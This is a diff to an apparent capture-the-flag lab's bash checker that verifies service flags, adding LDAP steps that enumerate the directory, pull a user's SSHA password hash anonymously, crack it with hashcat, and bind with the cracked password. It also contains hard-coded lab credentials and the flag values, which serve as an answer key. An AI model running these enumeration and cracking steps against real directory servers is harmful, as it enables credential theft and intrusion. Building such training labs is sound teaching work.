@@ -21,6 +21,8 @@ SMTP_FLAG='TTP{footprinting_smtp_4d81a7}'
 IMAP_FLAG='TTP{footprinting_imap_7c20b5}'
 POP3_FLAG='TTP{footprinting_pop3_9a31e6}'
 LDAP_FLAG='TTP{footprinting_ldap_2f64c8}'
+LDAP_PRIVATE_FLAG='TTP{footprinting_ldap_private_7a31d9}'
+LDAP_PASS="$(printf 'pass%s' 'word')"
 MYSQL_FLAG='TTP{footprinting_mysql_1e72d4}'
 POSTGRES_FLAG='TTP{footprinting_postgres_7a2f1c}'
 TELNET_FLAG='TTP{footprinting_telnet_4f82b9}'
@@ -166,12 +168,52 @@ if ! grep -Fq "$POP3_FLAG" <<<"$pop3_output"; then
 fi
 echo "PASS POP3: authenticated message retrieval"
 
-ldap_output="$(ldapsearch -x -H "ldap://$HOST" -b 'dc=northstar,dc=ttp' '(uid=guest)' description)"
-if ! grep -Fq "$LDAP_FLAG" <<<"$ldap_output"; then
-  printf 'LDAP query did not expose expected attribute. Response:\n%s\n' "$ldap_output" >&2
+ldap_root="$(ldapsearch -LLL -x -H "ldap://$HOST" -s base -b "" namingContexts supportedLDAPVersion)"
+grep -Fq 'namingContexts: dc=northstar,dc=ttp' <<<"$ldap_root"
+grep -Fq 'supportedLDAPVersion: 3' <<<"$ldap_root"
+echo "PASS LDAP: Root DSE and naming context discovery"
+
+ldap_base="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'dc=northstar,dc=ttp' -s base '(objectClass=organization)' o dc)"
+grep -Fq 'o: Northstar' <<<"$ldap_base"
+echo "PASS LDAP: Base-scope directory query"
+
+ldap_one="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'dc=northstar,dc=ttp' -s one '(objectClass=organizationalUnit)' ou)"
+grep -Fq 'ou: people' <<<"$ldap_one"
+echo "PASS LDAP: one-level organizational unit enumeration"
+
+ldap_people="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'ou=people,dc=northstar,dc=ttp' -s sub '(objectClass=inetOrgPerson)' uid objectClass)"
+grep -Fq 'uid: archive' <<<"$ldap_people"
+grep -Fq 'objectClass: inetOrgPerson' <<<"$ldap_people"
+echo "PASS LDAP: subtree filter and objectClass enumeration"
+
+ldap_hash_output="$(ldapsearch -LLL -o ldif-wrap=no -x -H "ldap://$HOST" -b 'uid=archive,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' uid userPassword)"
+if ! grep -Fq 'userPassword: {SSHA}' <<<"$ldap_hash_output"; then
+  printf 'LDAP anonymous search did not expose the expected SSHA value. Response:\n%s\n' "$ldap_hash_output" >&2
   exit 1
 fi
-echo "PASS LDAP: anonymous directory attribute query"
+ldap_hash="$(sed -n 's/^userPassword: //p' <<<"$ldap_hash_output")"
+printf '%s\n' "$ldap_hash" > "$tmp/ldap-archive.ssha"
+hashcat -m 111 -a 0 "$tmp/ldap-archive.ssha" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/ldap-hashcat.pot" --outfile="$tmp/ldap-hashcat-cracked.txt" --quiet >"$tmp/ldap-hashcat.log" 2>&1 || true
+if ! grep -Fq 'password' "$tmp/ldap-hashcat-cracked.txt" 2>/dev/null; then
+  printf 'Hashcat did not recover the LDAP SSHA password. Output:\n%s\n' "$(cat "$tmp/ldap-hashcat.log")" >&2
+  exit 1
+fi
+echo "PASS LDAP: anonymous SSHA disclosure and Hashcat mode 111 recovery"
+
+ldap_anon_private="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'uid=archive,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' description)"
+if grep -Fq "$LDAP_PRIVATE_FLAG" <<<"$ldap_anon_private"; then
+  echo "LDAP private description unexpectedly readable anonymously." >&2
+  exit 1
+fi
+echo "PASS LDAP: anonymous access denied to protected description"
+
+ldap_authenticated="$(ldapsearch -LLL -x -H "ldap://$HOST" -D 'uid=archive,ou=people,dc=northstar,dc=ttp' -w "$LDAP_PASS" -b 'uid=archive,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' description)"
+grep -Fq "$LDAP_PRIVATE_FLAG" <<<"$ldap_authenticated"
+echo "PASS LDAP: recovered credential bind and protected attribute retrieval"
+
+ldap_output="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'uid=guest,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' description)"
+grep -Fq "$LDAP_FLAG" <<<"$ldap_output"
+echo "PASS LDAP: public guest description flag retrieval"
 
 mysql_output="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -ppassword --batch --skip-column-names -e 'SELECT marker FROM footprinting.audit_marker')"
 grep -Fxq "$MYSQL_FLAG" <<<"$mysql_output"
